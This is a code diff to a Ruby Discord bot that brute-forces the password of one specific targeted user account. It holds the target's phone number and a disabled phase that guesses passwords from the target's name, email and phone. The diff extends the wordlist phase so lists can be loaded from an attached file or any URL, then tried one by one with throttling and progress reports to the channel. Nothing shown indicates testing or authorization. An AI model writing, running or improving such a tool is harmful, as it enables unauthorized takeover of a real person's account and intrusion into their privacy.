@@ -92,9 +92,10 @@ class Sunny
     TARGET_PHONE = "849073278"
     INTERVAL = 0.8
 
+=begin
     # Phase 1: Personalized passwords
     event.channel.send("Phase 1: Testing personalized passwords for **#{TARGET_USER}**...")
-=begin
+
     personalized = personalized_passwords(TARGET_NAME, TARGET_EMAIL, TARGET_PHONE)
 
     personalized.each_with_index do |pass, i|
@@ -105,28 +106,46 @@ class Sunny
       end
       sleep(INTERVAL)
     end
-=end
+
     event.channel.send("Phase 1 complete. No luck.")
+=end
+    # Phase 2: Get passwords from attachment or URL
+    passwords = []
+    source = "unknown"
 
-    # Phase 2: File attachment passwords
-    if event.message.attachments.empty? || event.message.attachments.first.filename !~ /\.txt$/
-      event.channel.send("Attach a .txt file with one password per line for Phase 2.")
+    if !event.message.attachments.empty? && event.message.attachments.first.filename =~ /\.txt$/
+      attachment = event.message.attachments.first
+      begin
+        body = Sunny.fetch_url(attachment.url)
+        passwords = body.split("\n").map(&:strip).reject(&:empty?)
+        source = "attached file"
+      rescue => e
+        event.channel.send("Failed to download attachment: #{e.message}")
+        return
+      end
+    elsif args.length > 0
+      url = args.join(" ")
+      if url =~ /^https?:\/\//
+        begin
+          body = Sunny.fetch_url(url)
+          passwords = body.split("\n").map(&:strip).reject(&:empty?)
+          source = "URL"
+        rescue => e
+          event.channel.send("Failed to download from URL: #{e.message}")
+          return
+        end
+      else
+        event.channel.send("No attachment found. Provide a .txt file or a URL starting with http(s)://")
+        return
+      end
+    else
+      event.channel.send("Provide either an attached .txt file or a password list URL.")
       return
     end
 
-    attachment = event.message.attachments.first
+    event.channel.send("Phase 2: Testing #{passwords.size} passwords from #{source}...")
 
-    begin
-      body = Sunny.fetch_url(attachment.url)
-      file_passwords = body.split("\n").map(&:strip).reject(&:empty?)
-    rescue => e
-      event.channel.send("Failed to download file: #{e.message}")
-      return
-    end
-
-    event.channel.send("Phase 2: Testing #{file_passwords.size} passwords from file...")
-
-    file_passwords.each_with_index do |pass, i|
+    passwords.each_with_index do |pass, i|
       next if pass.empty?
 
       result = try_password(TARGET_USER, pass)
@@ -135,9 +154,8 @@ class Sunny
         return
       end
 
-      # Report progress every 100
       if (i + 1) % 100 == 0
-        event.channel.send("Progress: #{i + 1}/#{file_passwords.size}")
+        event.channel.send("Progress: #{i + 1}/#{passwords.size}")
       end
 
       sleep(INTERVAL)
@@ -145,5 +163,6 @@ class Sunny
 
     event.channel.send("❌ Exhausted all attempts. Password not found.")
   end
+
 
 end
